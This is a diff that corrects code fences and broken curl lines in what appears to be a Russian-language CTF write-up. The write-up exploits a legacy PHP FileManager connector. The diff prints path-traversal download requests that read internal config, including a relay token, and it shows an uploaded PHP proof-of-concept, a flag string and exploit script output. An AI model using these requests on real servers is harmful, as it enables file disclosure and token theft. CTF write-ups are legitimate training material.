@@ -398,7 +398,8 @@ $ curl -s "http://89.108.127.99:8094/js/filemanager/connectors/php/filemanager.p
   ],
   "Error": "",
   "Code": 0
-}```
+}
+```
 
 Структура приложения: `public/` — это docroot (то, что мы видели листингом `/`),
 а рядом с ним лежит `config/` — то самое "внутреннее окружение",
@@ -408,8 +409,8 @@ $ curl -s "http://89.108.127.99:8094/js/filemanager/connectors/php/filemanager.p
 
 > Косвенное подтверждение — `/api/overview.php`:
 > 
-> ```
-> curl -s "http://89.108.127.99:8094/js/filemanager/connectors/php/filemanager.php?mode=d> ownload&path=/js/filemanager/../../../public/api/overview.php"
+> ```bash
+> curl -s "http://89.108.127.99:8094/js/filemanager/connectors/php/filemanager.php?mode=download&path=/js/filemanager/../../../public/api/overview.php"
 > ```
 > 
 > ```php
@@ -434,7 +435,7 @@ final class ProjectConfiguration
     ...
 }
 
-$ curl -s "http://89.108.127.99:8094/js/filemanager/connectors/php/filemanager.php?mode> =download&path=/js/filemanager/../../../config/clearing-relay.json"
+$ curl -s "http://89.108.127.99:8094/js/filemanager/connectors/php/filemanager.php?mode=download&path=/js/filemanager/../../../config/clearing-relay.json"
 {
   "bridge_id": "latis-operator-console",
   "relay_token": "latis-ops-26-10-fa72dd90-a861-4f2e-9ad9-f726b3b1c26a",
@@ -493,7 +494,7 @@ $ curl -s "http://89.108.127.99:8094/js/filemanager/uploads/poc_a1b2c3d4.php"
 
 Seal-сервис принял запрос с localhost (для него наш скрипт — "легитимный локальный процесс"), проверил только наличие заголовка `X-Latis-Relay` с токеном и выдал аттестат. Флаг — в поле `control_marker`:
 
-```
+```text
 CTF365{l3g4cy_f1l3m4n4g3r_t0_1nt3rn4l_s34l}
 ```
 
@@ -550,7 +551,7 @@ $ curl -s ".../filemanager.php?mode=delete&path=/js/filemanager/uploads/poc_a1b2
 
 Вывод прогона PoC:
 
-```
+```console
 $ python3 exploit.py
 [*] 1/7    портал доступен (200), X-Powered-By: PHP/8.3.36
 [*] 2/7    portal-core.js: CKEditor -> /js/filemanager/ (FileManager 0.8.1, legacy)
